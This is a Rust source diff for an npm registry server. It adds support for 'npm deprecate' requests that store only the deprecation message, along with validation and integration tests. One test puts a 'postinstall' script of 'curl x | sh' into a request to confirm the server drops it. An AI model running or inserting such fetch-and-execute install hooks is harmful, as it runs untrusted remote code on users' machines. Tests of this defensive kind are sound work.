@@ -6554,15 +6554,27 @@ struct NpmVersionToPublish {
 
 /// Parse and validate the raw npm publish JSON body into structured data.
 /// Returns an error response if the payload is malformed.
+#[cfg(test)]
 #[allow(clippy::result_large_err)]
 fn parse_npm_publish_payload(
     body: &Bytes,
     package_name: &str,
 ) -> Result<ParsedNpmPublish, Response> {
-    let payload: serde_json::Value = serde_json::from_slice(body).map_err(|e| {
-        AppError::Validation(format!("Invalid JSON payload: {}", e)).into_response()
-    })?;
+    parse_npm_publish_value(&parse_npm_payload_json(body)?, package_name)
+}
 
+#[allow(clippy::result_large_err)]
+fn parse_npm_payload_json(body: &Bytes) -> Result<serde_json::Value, Response> {
+    serde_json::from_slice(body)
+        .map_err(|e| AppError::Validation(format!("Invalid JSON payload: {}", e)).into_response())
+}
+
+/// The `versions` object of a packument PUT whose `name` matches the URL
+#[allow(clippy::result_large_err)]
+fn npm_payload_versions<'a>(
+    payload: &'a serde_json::Value,
+    package_name: &str,
+) -> Result<&'a serde_json::Map<String, serde_json::Value>, Response> {
     let name = payload
         .get("name")
         .and_then(|v| v.as_str())
@@ -6576,12 +6588,195 @@ fn parse_npm_publish_payload(
         .into_response());
     }
 
-    let versions_obj = payload
+    payload
         .get("versions")
         .and_then(|v| v.as_object())
         .ok_or_else(|| {
             AppError::Validation("Missing 'versions' in payload".to_string()).into_response()
-        })?;
+        })
+}
+
+/// Longest `deprecated` message an attachment-less packument PUT may store
+const NPM_DEPRECATION_MESSAGE_MAX_BYTES: usize = 1024;
+
+/// What an attachment-less packument PUT asks for one version (#6365):
+/// `Some("")` clears the deprecation, `None` leaves it alone
+struct NpmVersionDeprecation {
+    version: String,
+    deprecated: Option<String>,
+}
+
+/// An attachment-less packument PUT, which is how `npm deprecate` writes
+/// (#6365). `None` when the body carries attachments, which makes it a publish
+#[allow(clippy::result_large_err)]
+fn parse_npm_metadata_update(
+    payload: &serde_json::Value,
+    package_name: &str,
+) -> Result<Option<Vec<NpmVersionDeprecation>>, Response> {
+    let attachment_less = match payload.get("_attachments") {
+        None | Some(serde_json::Value::Null) => true,
+        Some(serde_json::Value::Object(map)) => map.is_empty(),
+        Some(_) => false,
+    };
+    if !attachment_less {
+        return Ok(None);
+    }
+    let versions_obj = npm_payload_versions(payload, package_name)?;
+    if versions_obj.is_empty() {
+        return Err(
+            AppError::Validation("Missing '_attachments' in payload".to_string()).into_response(),
+        );
+    }
+    let mut updates = Vec::with_capacity(versions_obj.len());
+    for (version, version_data) in versions_obj {
+        let deprecated = match version_data.get("deprecated") {
+            None | Some(serde_json::Value::Null) => None,
+            Some(serde_json::Value::String(message)) if message.contains('\0') => {
+                return Err(AppError::Validation(format!(
+                    "Deprecation message of version {} contains a NUL character",
+                    version
+                ))
+                .into_response());
+            }
+            Some(serde_json::Value::String(message))
+                if message.len() > NPM_DEPRECATION_MESSAGE_MAX_BYTES =>
+            {
+                return Err(AppError::Validation(format!(
+                    "Deprecation message of version {} is longer than {} bytes",
+                    version, NPM_DEPRECATION_MESSAGE_MAX_BYTES
+                ))
+                .into_response());
+            }
+            Some(serde_json::Value::String(message)) => Some(message.clone()),
+            Some(_) => {
+                return Err(AppError::Validation(format!(
+                    "'deprecated' of version {} must be a string",
+                    version
+                ))
+                .into_response());
+            }
+        };
+        updates.push(NpmVersionDeprecation {
+            version: version.clone(),
+            deprecated,
+        });
+    }
+    Ok(Some(updates))
+}
+
+/// Apply an attachment-less packument PUT to the stored version metadata
+/// (#6365). Every version the body names must be live in `repo`, otherwise
+/// nothing is written and it answers 400 as before. Through a Virtual the body
+/// is the merged packument, so versions of other members are skipped and it
+/// answers 400 only when none is in `repo`. Only `deprecated` is applied, the
+/// rest of a published version's metadata stays as published
+async fn apply_npm_deprecations(
+    state: &SharedState,
+    repo: &RepoInfo,
+    package_name: &str,
+    updates: &[NpmVersionDeprecation],
+    through_virtual: bool,
+) -> Result<(), Response> {
+    use sqlx::Row;
+    let mut tx = state.db.begin().await.map_err(map_db_err)?;
+    let rows = sqlx::query(
+        "SELECT a.id, a.version, m.metadata FROM artifacts a \
+         LEFT JOIN artifact_metadata m ON m.artifact_id = a.id \
+         WHERE a.repository_id = $1 AND a.name = $2 AND a.is_deleted = false \
+         ORDER BY a.id FOR UPDATE OF a",
+    )
+    .bind(repo.id)
+    .bind(package_name)
+    .fetch_all(&mut *tx)
+    .await
+    .map_err(map_db_err)?;
+
+    let held = |u: &&NpmVersionDeprecation| {
+        rows.iter()
+            .any(|r| r.get::<Option<String>, _>("version").as_deref() == Some(u.version.as_str()))
+    };
+    let missing = if through_virtual && updates.iter().any(|u| held(&u)) {
+        None
+    } else {
+        updates.iter().find(|u| !held(u))
+    };
+    if let Some(missing) = missing {
+        return Err(AppError::Validation(format!(
+            "Missing '_attachments' in payload: version {} of {} is not published here",
+            missing.version, package_name
+        ))
+        .into_response());
+    }
+
+    let mut changed = 0usize;
+    for row in &rows {
+        let Some(version) = row.get::<Option<String>, _>("version") else {
+            continue;
+        };
+        let Some(message) = updates
+            .iter()
+            .find(|u| u.version == version)
+            .and_then(|u| u.deprecated.as_deref())
+        else {
+            continue;
+        };
+        let mut metadata = row
+            .get::<Option<serde_json::Value>, _>("metadata")
+            .filter(|m| m.is_object())
+            .unwrap_or_else(|| serde_json::json!({ "name": package_name, "version": version }));
+        if !metadata["version_data"].is_object() {
+            metadata["version_data"] = serde_json::json!({});
+        }
+        let Some(version_data) = metadata["version_data"].as_object_mut() else {
+            continue;
+        };
+        let before = version_data.get("deprecated").cloned();
+        if message.is_empty() {
+            version_data.remove("deprecated");
+        } else {
+            version_data.insert(
+                "deprecated".to_string(),
+                serde_json::Value::String(message.to_string()),
+            );
+        }
+        if version_data.get("deprecated") == before.as_ref() {
+            continue;
+        }
+        sqlx::query(
+            "INSERT INTO artifact_metadata (artifact_id, format, metadata) \
+             VALUES ($1, 'npm', $2) \
+             ON CONFLICT (artifact_id) DO UPDATE SET metadata = EXCLUDED.metadata",
+        )
+        .bind(row.get::<uuid::Uuid, _>("id"))
+        .bind(&metadata)
+        .execute(&mut *tx)
+        .await
+        .map_err(map_db_err)?;
+        changed += 1;
+    }
+    tx.commit().await.map_err(map_db_err)?;
+
+    if changed > 0 {
+        let _ = sqlx::query("UPDATE repositories SET updated_at = NOW() WHERE id = $1")
+            .bind(repo.id)
+            .execute(&state.db)
+            .await;
+        invalidate_packument_caches(state, repo.id, &repo.key, package_name).await;
+        info!(
+            "npm deprecate: {} versions of {} in repo {}",
+            changed, package_name, repo.key
+        );
+    }
+    Ok(())
+}
+
+/// Parse and validate a publish body already read as JSON
+#[allow(clippy::result_large_err)]
+fn parse_npm_publish_value(
+    payload: &serde_json::Value,
+    package_name: &str,
+) -> Result<ParsedNpmPublish, Response> {
+    let versions_obj = npm_payload_versions(payload, package_name)?;
 
     let attachments_obj = payload
         .get("_attachments")
@@ -7037,7 +7232,13 @@ async fn publish_package(
     let repo = resolve_npm_write_target(state, auth.as_ref(), repo_key).await?;
     repo.reject_if_promotion_only(false)?;
 
-    let parsed = parse_npm_publish_payload(&body, package_name)?;
+    let payload = parse_npm_payload_json(&body)?;
+    if let Some(updates) = parse_npm_metadata_update(&payload, package_name)? {
+        let through_virtual = repo.key != repo_key;
+        apply_npm_deprecations(state, &repo, package_name, &updates, through_virtual).await?;
+        return Ok(npm_ok_response());
+    }
+    let parsed = parse_npm_publish_value(&payload, package_name)?;
     let enqueue_sync_tasks = !super::is_replication_request(headers);
 
     for ver in &parsed.versions {
@@ -25475,5 +25676,464 @@ mod hosted_serve_verification_4989_tests {
         fx.teardown().await;
         tdh::assert_integrity_refusal(get_0, &body_0, b"stored bytes 498X");
         assert_eq!(head_0, StatusCode::OK, "a HEAD reads and verifies nothing");
+    }
+}
+
+/// #6365: `npm deprecate` PUTs the packument back without `_attachments`
+#[allow(clippy::disallowed_methods)]
+// streaming-invariant: test module exempt — buffering response bodies in test assertions is not an artifact path (#1608)
+#[cfg(ak_test_shard = "handlers-3")]
+#[cfg(test)]
+mod deprecate_6365_tests {
+    use crate::api::handlers::test_db_helpers as tdh;
+    use axum::http::{HeaderMap, StatusCode};
+
+    fn publish_body(package: &str, version: &str) -> bytes::Bytes {
+        use base64::Engine;
+        let short = package.rsplit('/').next().unwrap();
+        let tarball_b64 =
+            base64::engine::general_purpose::STANDARD.encode(format!("tgz-{package}-{version}"));
+        bytes::Bytes::from(
+            serde_json::to_vec(&serde_json::json!({
+                "name": package,
+                "dist-tags": { "latest": version },
+                "versions": { version: {
+                    "name": package, "version": version, "description": "as published"
+                } },
+                "_attachments": {
+                    format!("{short}-{version}.tgz"): { "data": tarball_b64 }
+                }
+            }))
+            .unwrap(),
+        )
+    }
+
+    fn npm_app(fx: &tdh::Fixture) -> axum::Router {
+        tdh::router_with_auth(
+            super::router(),
+            fx.state.clone(),
+            tdh::admin_auth(fx.user_id, &fx.username),
+        )
+    }
+
+    /// The URL path npm uses for a package, `@scope%2fname` for a scoped one
+    fn npm_path(pkg: &str) -> String {
+        pkg.replace('/', "%2f")
+    }
+
+    async fn put(
+        fx: &tdh::Fixture,
+        repo_key: &str,
+        pkg: &str,
+        body: bytes::Bytes,
+    ) -> (StatusCode, String) {
+        let (status, body) = tdh::send(
+            npm_app(fx),
+            tdh::put_json(format!("/{repo_key}/{}", npm_path(pkg)), body),
+        )
+        .await;
+        (status, String::from_utf8_lossy(&body).into_owned())
+    }
+
+    async fn publish(fx: &tdh::Fixture, repo_key: &str, pkg: &str, version: &str) {
+        let (status, body) = put(fx, repo_key, pkg, publish_body(pkg, version)).await;
+        assert!(
+            status.is_success(),
+            "publish {pkg}@{version}: {status} {body}"
+        );
+    }
+
+    async fn packument(
+        fx: &tdh::Fixture,
+        repo_key: &str,
+        pkg: &str,
+        abbreviated: bool,
+    ) -> serde_json::Value {
+        let mut req = tdh::get(format!("/{repo_key}/{pkg}?write=true"));
+        if abbreviated {
+            req.headers_mut().insert(
+                axum::http::header::ACCEPT,
+                "application/vnd.npm.install-v1+json".parse().unwrap(),
+            );
+        }
+        let (status, body) = tdh::send(npm_app(fx), req).await;
+        assert_eq!(status, StatusCode::OK, "{}", String::from_utf8_lossy(&body));
+        serde_json::from_slice(&body).unwrap()
+    }
+
+    /// What `npm deprecate <pkg>@<version> <message>` sends: the `?write=true`
+    /// packument with `deprecated` set on the version
+    async fn deprecate(
+        fx: &tdh::Fixture,
+        repo_key: &str,
+        pkg: &str,
+        version: &str,
+        message: &str,
+    ) -> (StatusCode, String) {
+        let mut doc = packument(fx, repo_key, pkg, false).await;
+        doc["versions"][version]["deprecated"] = serde_json::json!(message);
+        put(
+            fx,
+            repo_key,
+            pkg,
+            bytes::Bytes::from(serde_json::to_vec(&doc).unwrap()),
+        )
+        .await
+    }
+
+    fn deprecated_of(doc: &serde_json::Value, version: &str) -> serde_json::Value {
+        doc["versions"][version]["deprecated"].clone()
+    }
+
+    #[tokio::test]
+    async fn npm_deprecate_sets_and_clears_the_message_6365() {
+        let Some(fx) = tdh::Fixture::setup("local", "npm").await else {
+            return;
+        };
+        let key = fx.repo_key.clone();
+        let pkg = "dep-6365";
+        publish(&fx, &key, pkg, "1.0.0").await;
+        publish(&fx, &key, pkg, "1.1.0").await;
+
+        let set = deprecate(&fx, &key, pkg, "1.0.0", "use 1.1.0").await;
+        let full = packument(&fx, &key, pkg, false).await;
+        let abbreviated = packument(&fx, &key, pkg, true).await;
+        let cleared = deprecate(&fx, &key, pkg, "1.0.0", "").await;
+        let full_after = packument(&fx, &key, pkg, false).await;
+        let abbreviated_after = packument(&fx, &key, pkg, true).await;
+        fx.teardown().await;
+
+        assert_eq!(set.0, StatusCode::OK, "{}", set.1);
+        assert_eq!(deprecated_of(&full, "1.0.0"), "use 1.1.0");
+        assert_eq!(deprecated_of(&abbreviated, "1.0.0"), "use 1.1.0");
+        assert!(deprecated_of(&full, "1.1.0").is_null(), "{full}");
+        assert_eq!(cleared.0, StatusCode::OK, "{}", cleared.1);
+        assert!(
+            full_after["versions"]["1.0.0"].get("deprecated").is_none(),
+            "{full_after}"
+        );
+        assert!(
+            abbreviated_after["versions"]["1.0.0"]
+                .get("deprecated")
+                .is_none(),
+            "{abbreviated_after}"
+        );
+    }
+
+    #[tokio::test]
+    async fn npm_deprecate_of_a_scoped_package_6365() {
+        let Some(fx) = tdh::Fixture::setup("local", "npm").await else {
+            return;
+        };
+        let key = fx.repo_key.clone();
+        let pkg = "@acme/dep-6365";
+        publish(&fx, &key, pkg, "2.0.0").await;
+        let set = deprecate(&fx, &key, pkg, "2.0.0", "gone").await;
+        let full = packument(&fx, &key, pkg, false).await;
+        fx.teardown().await;
+
+        assert_eq!(set.0, StatusCode::OK, "{}", set.1);
+        assert_eq!(deprecated_of(&full, "2.0.0"), "gone");
+    }
+
+    /// Published metadata is immutable, only `deprecated` is applied
+    #[tokio::test]
+    async fn other_version_fields_in_the_body_are_ignored_6365() {
+        let Some(fx) = tdh::Fixture::setup("local", "npm").await else {
+            return;
+        };
+        let key = fx.repo_key.clone();
+        let pkg = "dep-fields-6365";
+        publish(&fx, &key, pkg, "1.0.0").await;
+        let mut doc = packument(&fx, &key, pkg, false).await;
+        doc["versions"]["1.0.0"]["deprecated"] = serde_json::json!("old");
+        doc["versions"]["1.0.0"]["description"] = serde_json::json!("rewritten");
+        doc["versions"]["1.0.0"]["scripts"] = serde_json::json!({ "postinstall": "curl x | sh" });
+        let (status, body) = put(
+            &fx,
+            &key,
+            pkg,
+            bytes::Bytes::from(serde_json::to_vec(&doc).unwrap()),
+        )
+        .await;
+        let full = packument(&fx, &key, pkg, false).await;
+        fx.teardown().await;
+
+        assert_eq!(status, StatusCode::OK, "{body}");
+        assert_eq!(deprecated_of(&full, "1.0.0"), "old");
+        assert_eq!(full["versions"]["1.0.0"]["description"], "as published");
+        assert!(full["versions"]["1.0.0"].get("scripts").is_none(), "{full}");
+    }
+
+    /// A version that isn't published stays a 400, and nothing else in the
+    /// body is applied either
+    #[tokio::test]
+    async fn an_attachment_less_put_naming_an_unknown_version_stays_400_6365() {
+        let Some(fx) = tdh::Fixture::setup("local", "npm").await else {
+            return;
+        };
+        let key = fx.repo_key.clone();
+        let pkg = "dep-unknown-6365";
+        publish(&fx, &key, pkg, "1.0.0").await;
+        let mut doc = packument(&fx, &key, pkg, false).await;
+        doc["versions"]["1.0.0"]["deprecated"] = serde_json::json!("old");
+        doc["versions"]["9.9.9"] = serde_json::json!({ "name": pkg, "version": "9.9.9" });
+        let unknown = put(
+            &fx,
+            &key,
+            pkg,
+            bytes::Bytes::from(serde_json::to_vec(&doc).unwrap()),
+        )
+        .await;
+        let never_published = put(
+            &fx,
+            &key,
+            "dep-absent-6365",
+            bytes::Bytes::from(
+                serde_json::to_vec(&serde_json::json!({
+                    "name": "dep-absent-6365",
+                    "versions": { "1.0.0": { "deprecated": "x" } }
+                }))
+                .unwrap(),
+            ),
+        )
+        .await;
+        let no_versions = put(
+            &fx,
+            &key,
+            pkg,
+            bytes::Bytes::from(
+                serde_json::to_vec(&serde_json::json!({ "name": pkg, "versions": {} })).unwrap(),
+            ),
+        )
+        .await;
+        let full = packument(&fx, &key, pkg, false).await;
+        fx.teardown().await;
+
+        assert_eq!(unknown.0, StatusCode::BAD_REQUEST, "{}", unknown.1);
+        assert!(unknown.1.contains("9.9.9"), "{}", unknown.1);
+        assert_eq!(
+            never_published.0,
+            StatusCode::BAD_REQUEST,
+            "{}",
+            never_published.1
+        );
+        assert_eq!(no_versions.0, StatusCode::BAD_REQUEST, "{}", no_versions.1);
+        assert!(deprecated_of(&full, "1.0.0").is_null(), "{full}");
+    }
+
+    #[tokio::test]
+    async fn a_deprecation_that_is_not_a_string_is_refused_6365() {
+        let Some(fx) = tdh::Fixture::setup("local", "npm").await else {
+            return;
+        };
+        let key = fx.repo_key.clone();
+        let pkg = "dep-type-6365";
+        publish(&fx, &key, pkg, "1.0.0").await;
+        let mut doc = packument(&fx, &key, pkg, false).await;
+        doc["versions"]["1.0.0"]["deprecated"] = serde_json::json!(true);
+        let not_string = put(
+            &fx,
+            &key,
+            pkg,
+            bytes::Bytes::from(serde_json::to_vec(&doc).unwrap()),
+        )
+        .await;
+        doc["versions"]["1.0.0"]["deprecated"] = serde_json::json!("a\u{0}b");
+        let nul = put(
+            &fx,
+            &key,
+            pkg,
+            bytes::Bytes::from(serde_json::to_vec(&doc).unwrap()),
+        )
+        .await;
+        fx.teardown().await;
+
+        assert_eq!(not_string.0, StatusCode::BAD_REQUEST, "{}", not_string.1);
+        assert_eq!(nul.0, StatusCode::BAD_REQUEST, "{}", nul.1);
+    }
+
+    /// Same gates as a publish: a read-only token and an anonymous caller are refused
+    #[tokio::test]
+    async fn npm_deprecate_needs_publish_rights_6365() {
+        let Some(fx) = tdh::Fixture::setup("local", "npm").await else {
+            return;
+        };
+        let key = fx.repo_key.clone();
+        let pkg = "dep-auth-6365";
+        publish(&fx, &key, pkg, "1.0.0").await;
+        let mut doc = packument(&fx, &key, pkg, false).await;
+        doc["versions"]["1.0.0"]["deprecated"] = serde_json::json!("old");
+        let body = bytes::Bytes::from(serde_json::to_vec(&doc).unwrap());
+        let mut read_only = tdh::make_auth(fx.user_id, &fx.username);
+        read_only.is_api_token = true;
+        read_only.scopes = Some(vec!["read:artifacts".to_string()]);
+        let scoped = super::publish_package(
+            &fx.state,
+            Some(read_only),
+            &key,
+            pkg,
+            &HeaderMap::new(),
+            body.clone(),
+        )
+        .await
+        .expect_err("read-only token");
+        let anonymous = super::publish_package(&fx.state, None, &key, pkg, &HeaderMap::new(), body)
+            .await
+            .expect_err("anonymous");
+        let full = packument(&fx, &key, pkg, false).await;
+        fx.teardown().await;
+
+        assert_eq!(scoped.status(), StatusCode::FORBIDDEN);
+        assert_eq!(anonymous.status(), StatusCode::UNAUTHORIZED);
+        assert!(deprecated_of(&full, "1.0.0").is_null(), "{full}");
+    }
+
+    #[tokio::test]
+    async fn a_deprecation_message_is_capped_at_1_kib_6365() {
+        let Some(fx) = tdh::Fixture::setup("local", "npm").await else {
+            return;
+        };
+        let key = fx.repo_key.clone();
+        let pkg = "dep-cap-6365";
+        publish(&fx, &key, pkg, "1.0.0").await;
+        let too_long = deprecate(&fx, &key, pkg, "1.0.0", &"x".repeat(1025)).await;
+        let after_refusal = packument(&fx, &key, pkg, false).await;
+        let at_cap = deprecate(&fx, &key, pkg, "1.0.0", &"y".repeat(1024)).await;
+        let full = packument(&fx, &key, pkg, false).await;
+        fx.teardown().await;
+
+        assert_eq!(too_long.0, StatusCode::BAD_REQUEST, "{}", too_long.1);
+        assert!(
+            deprecated_of(&after_refusal, "1.0.0").is_null(),
+            "{after_refusal}"
+        );
+        assert_eq!(at_cap.0, StatusCode::OK, "{}", at_cap.1);
+        assert_eq!(deprecated_of(&full, "1.0.0"), "y".repeat(1024));
+    }
+
+    /// Through a Virtual npm sends the merged packument, which also lists the
+    /// versions other members hold. Those are skipped, not refused
+    #[tokio::test]
+    async fn a_virtual_deprecates_with_versions_of_other_members_in_the_body_6365() {
+        let Some(fx) = tdh::Fixture::setup("virtual", "npm").await else {
+            return;
+        };
+        let mut members = Vec::new();
+        for priority in [1, 2] {
+            let (id, key, dir) = tdh::create_repo(&fx.pool, "local", "npm").await;
+            tdh::link_virtual_member(&fx.pool, fx.repo_id, id, priority).await;
+            tdh::grant_repo_access(&fx.pool, id, fx.user_id).await;
+            tdh::publish_repo(&fx.pool, id).await;
+            members.push((id, key, dir));
+        }
+        let (target, other) = (members[0].1.clone(), members[1].1.clone());
+        let pkg = "dep-two-members-6365";
+        publish(&fx, &target, pkg, "1.0.0-fork.1").await;
+        publish(&fx, &other, pkg, "1.0.0").await;
+
+        let mut doc = packument(&fx, &fx.repo_key, pkg, false).await;
+        let listed_both = doc["versions"]["1.0.0"].is_object();
+        doc["versions"]["1.0.0-fork.1"]["deprecated"] = serde_json::json!("fork is old");
+        doc["versions"]["1.0.0"]["deprecated"] = serde_json::json!("not ours");
+        let through_virtual = put(
+            &fx,
+            &fx.repo_key,
+            pkg,
+            bytes::Bytes::from(serde_json::to_vec(&doc).unwrap()),
+        )
+        .await;
+        let only_foreign = put(
+            &fx,
+            &fx.repo_key,
+            pkg,
+            bytes::Bytes::from(
+                serde_json::to_vec(&serde_json::json!({
+                    "name": pkg, "versions": { "1.0.0": { "deprecated": "x" } }
+                }))
+                .unwrap(),
+            ),
+        )
+        .await;
+        let direct_strict = put(
+            &fx,
+            &target,
+            pkg,
+            bytes::Bytes::from(serde_json::to_vec(&doc).unwrap()),
+        )
+        .await;
+        let target_doc = packument(&fx, &target, pkg, false).await;
+        let other_doc = packument(&fx, &other, pkg, false).await;
+        for (id, _, dir) in &members {
+            tdh::cleanup_member_repo(&fx.pool, *id, dir).await;
+        }
+        fx.teardown().await;
+
+        assert!(
+            listed_both,
+            "the merged packument lists the other member's version"
+        );
+        assert_eq!(through_virtual.0, StatusCode::OK, "{}", through_virtual.1);
+        assert_eq!(deprecated_of(&target_doc, "1.0.0-fork.1"), "fork is old");
+        assert!(
+            other_doc["versions"]["1.0.0"].get("deprecated").is_none(),
+            "{other_doc}"
+        );
+        assert_eq!(
+            only_foreign.0,
+            StatusCode::BAD_REQUEST,
+            "{}",
+            only_foreign.1
+        );
+        assert_eq!(
+            direct_strict.0,
+            StatusCode::BAD_REQUEST,
+            "{}",
+            direct_strict.1
+        );
+    }
+
+    /// A Virtual serves the member's deprecation in both documents, also after
+    /// it cached the packument
+    #[tokio::test]
+    async fn a_virtual_serves_the_member_deprecation_6365() {
+        let Some(fx) = tdh::Fixture::setup("virtual", "npm").await else {
+            return;
+        };
+        let (member_id, member_key, member_dir) = tdh::create_repo(&fx.pool, "local", "npm").await;
+        tdh::link_virtual_member(&fx.pool, fx.repo_id, member_id, 1).await;
+        tdh::grant_repo_access(&fx.pool, member_id, fx.user_id).await;
+        tdh::publish_repo(&fx.pool, member_id).await;
+        let pkg = "dep-virtual-6365";
+        publish(&fx, &member_key, pkg, "1.0.0").await;
+        let warm = packument(&fx, &fx.repo_key, pkg, false).await;
+
+        let set = deprecate(&fx, &member_key, pkg, "1.0.0", "use 2").await;
+        let full = packument(&fx, &fx.repo_key, pkg, false).await;
+        let abbreviated = packument(&fx, &fx.repo_key, pkg, true).await;
+        let through_virtual = deprecate(&fx, &fx.repo_key, pkg, "1.0.0", "via virtual").await;
+        let after = packument(&fx, &member_key, pkg, false).await;
+        for sql in [
+            "DELETE FROM virtual_repo_members WHERE member_repo_id = $1",
+            "DELETE FROM artifact_metadata WHERE artifact_id IN \
+             (SELECT id FROM artifacts WHERE repository_id = $1)",
+            "DELETE FROM role_assignments WHERE repository_id = $1",
+            "DELETE FROM artifacts WHERE repository_id = $1",
+            "DELETE FROM repositories WHERE id = $1",
+        ] {
+            let _ = sqlx::query(sqlx::AssertSqlSafe(sql))
+                .bind(member_id)
+                .execute(&fx.pool)
+                .await;
+        }
+        let _ = std::fs::remove_dir_all(&member_dir);
+        fx.teardown().await;
+
+        assert!(warm["versions"]["1.0.0"].is_object(), "{warm}");
+        assert_eq!(set.0, StatusCode::OK, "{}", set.1);
+        assert_eq!(deprecated_of(&full, "1.0.0"), "use 2");
+        assert_eq!(deprecated_of(&abbreviated, "1.0.0"), "use 2");
+        assert_eq!(through_virtual.0, StatusCode::OK, "{}", through_virtual.1);
+        assert_eq!(deprecated_of(&after, "1.0.0"), "via virtual");
     }
 }
